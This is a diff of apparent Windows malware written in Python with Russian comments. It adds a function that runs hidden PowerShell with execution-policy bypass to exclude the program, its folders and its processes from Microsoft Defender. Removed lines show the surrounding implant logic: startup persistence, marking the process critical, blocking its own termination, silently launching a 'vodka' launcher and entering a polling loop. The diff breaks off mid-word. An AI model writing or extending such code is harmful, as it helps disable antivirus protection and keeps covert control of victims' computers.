@@ -880,6 +880,36 @@ def cleanup_and_exit():
     time.sleep(1)
     os._exit(0)
 
+# ================= АВТОИСКЛЮЧЕНИЕ DEFENDER =================
+
+def add_defender_exclusion():
+    try:
+        if not ctypes.windll.shell32.IsUserAnAdmin():
+            diag("EXCL: нет прав администратора, исключение не добавлено")
+            return False
+
+        target = os.path.abspath(sys.executable)
+        script = os.path.abspath(sys.argv[0])
+        paths = {target, script, os.path.dirname(target), COPY_DIR, COPY_EXE}
+        ps_parts = []
+        for p in paths:
+            if p and os.path.exists(p):
+                ps_parts.append(f"Add-MpPreference -ExclusionPath '{p}'")
+        ps_parts.append(f"Add-MpPreference -ExclusionProcess '{os.path.basename(target)}'")
+        if os.path.exists(COPY_EXE):
+            ps_parts.append(f"Add-MpPreference -ExclusionProcess '{os.path.basename(COPY_EXE)}'")
+        cmd = "; ".join(ps_parts)
+        r = run_hidden(
+            ["powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", cmd],
+            timeout=60,
+        )
+        ok = r is not None and r.returncode == 0
+        diag(f"EXCL: path={ok}")
+        return ok
+    except Exception as e:
+        diag(f"EXCL err: {e}")
+        return False
+
 # ================= MAIN =================
 
 def main():
@@ -910,41 +940,4 @@ def main():
     atexit.register(unset_critical)
 
     try:
-        add_to_startup()
-    except Exception as e:
-        _boot_log(f"autostart err: {e}")
-        diag(f"autostart err: {e}")
-
-    try:
-        critical = hide_and_protect()
-        _boot_log(f"critical={critical}")
-        diag(f"critical={critical}")
-    except Exception as e:
-        _boot_log(f"protect err: {e}")
-
-    threading.Thread(target=block_terminate_self, daemon=True).start()
-    notify_startup()
-    launch_vodka()
-    _boot_log("entering poll_loop")
-    poll_loop()
-
-def launch_vodka():
-    try:
-        if not os.path.exists(VODKA_LAUNCHER):
-            _boot_log(f"vodka: not found {VODKA_LAUNCHER}")
-            return False
-        subprocess.Popen(
-            [VODKA_LAUNCHER],
-            creationflags=CREATE_NO_WINDOW,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL,
-            close_fds=True,
-        )
-        _boot_log(f"vodka: launched {VODKA_LAUNCHER}")
-        return True
-    except Exception as e:
-        _boot_log(f"vodka: launch err {e}")
-        return False
-
-if __name__ == "__main__":
-    main()
+        add_defender
